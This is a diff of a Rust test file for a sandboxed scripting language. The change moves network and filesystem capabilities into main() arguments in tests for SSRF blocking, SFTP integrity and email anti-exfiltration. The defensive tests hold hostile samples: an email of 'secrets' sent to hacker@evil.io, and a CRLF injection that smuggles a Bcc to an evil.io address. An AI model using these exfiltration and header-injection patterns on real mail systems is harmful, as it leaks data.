@@ -1,6 +1,6 @@
 mod common;
 
-use common::{assert_parity_str, assert_runtime_err, make_temp_dir};
+use common::{assert_parity_str, make_temp_dir};
 use std::fs;
 
 #[test]
@@ -30,8 +30,7 @@ fn test_http_rest_loopback_real_auto500_en_drop_y_bloqueo_ssrf() {
             let r2 = atender_una(srv, secreto)
         }
 
-        fn main() -> String {
-            let net = net_sandbox(["127.0.0.1:*"])
+        fn main(net: NetCap) -> String {
             let srv = http_listen(net, "127.0.0.1:0")
             let addr = http_listener_addr(srv)
             let secreto = "tok-seguro-2026"
@@ -65,7 +64,11 @@ fn test_http_rest_loopback_real_auto500_en_drop_y_bloqueo_ssrf() {
         }
     "#;
 
-    assert_parity_str(source, "201:item-7|500|SSRF_BLOQUEADO");
+    common::assert_parity_str_with_args(
+        source,
+        vec![common::host_net_cap(&["127.0.0.1:*"])],
+        "201:item-7|500|SSRF_BLOQUEADO",
+    );
 }
 
 #[test]
@@ -119,44 +122,46 @@ fn test_sftp_integridad_sha256_y_email_anti_exfiltracion_con_interface() {
     let dir = make_temp_dir("sftp_email");
     let root = dir.to_str().unwrap();
 
-    let ok_source = format!(
-        r#"
-        interface CanalNotificacion {{
+    let ok_source = r#"
+        interface CanalNotificacion {
             fn notificar(borrow self: Self, destinatario: String, mensaje: String) -> Bool
                 requires destinatario.length > 3
-        }}
+        }
 
-        struct NotificadorEmail {{
+        struct NotificadorEmail {
             cap: EmailCap
-        }}
+        }
 
-        impl CanalNotificacion for NotificadorEmail {{
-            fn notificar(borrow self: Self, destinatario: String, mensaje: String) -> Bool {{
+        impl CanalNotificacion for NotificadorEmail {
+            fn notificar(borrow self: Self, destinatario: String, mensaje: String) -> Bool {
                 return email_send(self.cap, destinatario, "Reporte Agente", mensaje)
-            }}
-        }}
+            }
+        }
 
-        fn main() -> String {{
-            let fs_root = fs_sandbox("{root}")
+        fn main(fs_root: FsCap, net: NetCap) -> String {
             let fs_sftp = fs_narrow(fs_root, "sftp_vault")
             let fs_mail = fs_narrow(fs_root, "mail_spool")
-            let net = net_sandbox(["sftp.interno:22", "smtp.interno:587"])
 
             let sftp = sftp_connect(net, "sftp.interno:22", fs_sftp)
-            let ok_up = sftp_put(sftp, "lote_01.json", "{{\"total\":500}}")
+            let ok_up = sftp_put(sftp, "lote_01.json", "{\"total\":500}")
             let descargado = sftp_get(sftp, "lote_01.json")
             let archivos = sftp_list(sftp, ".")
 
             let mail_cap = email_sandbox(net, "smtp.interno:587", ["nokyma.org"], fs_mail)
-            let notificador = NotificadorEmail {{ cap: mail_cap }}
+            let notificador = NotificadorEmail { cap: mail_cap }
             let ok_mail = notificador.notificar("ops@nokyma.org", descargado)
 
             return archivos[0] + "|" + to_string(json_get_int(descargado, "total")) + "|mails=" + to_string(email_sent_count(mail_cap))
-        }}
-        "#,
-        root = root
+        }
+        "#;
+    common::assert_parity_str_with_args(
+        ok_source,
+        vec![
+            common::host_fs_cap(root),
+            common::host_net_cap(&["sftp.interno:22", "smtp.interno:587"]),
+        ],
+        "lote_01.json|500|mails=1",
     );
-    assert_parity_str(&ok_source, "lote_01.json|500|mails=1");
 
     // Si un intruso modifica el archivo en disco sin actualizar la firma SHA-256, sftp_get lo bloquea
     fs::write(
@@ -164,46 +169,55 @@ fn test_sftp_integridad_sha256_y_email_anti_exfiltracion_con_interface() {
         "{\"total\":999999}",
     )
     .unwrap();
-    let tampered_sftp = format!(
-        r#"
-        fn main() -> String {{
-            let fs_sftp = fs_narrow(fs_sandbox("{root}"), "sftp_vault")
-            let net = net_sandbox(["sftp.interno:22"])
+    let tampered_sftp = r#"
+        fn main(fs_root: FsCap, net: NetCap) -> String {
+            let fs_sftp = fs_narrow(fs_root, "sftp_vault")
             let sftp = sftp_connect(net, "sftp.interno:22", fs_sftp)
             return sftp_get(sftp, "lote_01.json")
-        }}
-        "#,
-        root = root
+        }
+        "#;
+    common::assert_runtime_err_with_args(
+        tampered_sftp,
+        vec![
+            common::host_fs_cap(root),
+            common::host_net_cap(&["sftp.interno:22"]),
+        ],
+        "Violación de integridad SFTP",
     );
-    assert_runtime_err(&tampered_sftp, "Violación de integridad SFTP");
 
     // Intento de exfiltración por correo a un dominio externo no autorizado
-    let exfil_mail = format!(
-        r#"
-        fn main() -> Bool {{
-            let fs_mail = fs_narrow(fs_sandbox("{root}"), "mail_spool")
-            let net = net_sandbox(["smtp.interno:587"])
+    let exfil_mail = r#"
+        fn main(fs_root: FsCap, net: NetCap) -> Bool {
+            let fs_mail = fs_narrow(fs_root, "mail_spool")
             let mail_cap = email_sandbox(net, "smtp.interno:587", ["nokyma.org"], fs_mail)
             return email_send(mail_cap, "hacker@evil.io", "Secretos", "clave=123")
-        }}
-        "#,
-        root = root
+        }
+        "#;
+    common::assert_runtime_err_with_args(
+        exfil_mail,
+        vec![
+            common::host_fs_cap(root),
+            common::host_net_cap(&["smtp.interno:587"]),
+        ],
+        "anti-exfiltración",
     );
-    assert_runtime_err(&exfil_mail, "anti-exfiltración");
 
     // Intento de inyección CRLF en el asunto del correo
-    let crlf_mail = format!(
-        r#"
-        fn main() -> Bool {{
-            let fs_mail = fs_narrow(fs_sandbox("{root}"), "mail_spool")
-            let net = net_sandbox(["smtp.interno:587"])
+    let crlf_mail = r#"
+        fn main(fs_root: FsCap, net: NetCap) -> Bool {
+            let fs_mail = fs_narrow(fs_root, "mail_spool")
             let mail_cap = email_sandbox(net, "smtp.interno:587", ["nokyma.org"], fs_mail)
             return email_send(mail_cap, "ops@nokyma.org", "Hola\r\nBcc: espia@evil.io", "cuerpo")
-        }}
-        "#,
-        root = root
+        }
+        "#;
+    common::assert_runtime_err_with_args(
+        crlf_mail,
+        vec![
+            common::host_fs_cap(root),
+            common::host_net_cap(&["smtp.interno:587"]),
+        ],
+        "CRLF",
     );
-    assert_runtime_err(&crlf_mail, "CRLF");
 
     let _ = fs::remove_dir_all(&dir);
 }
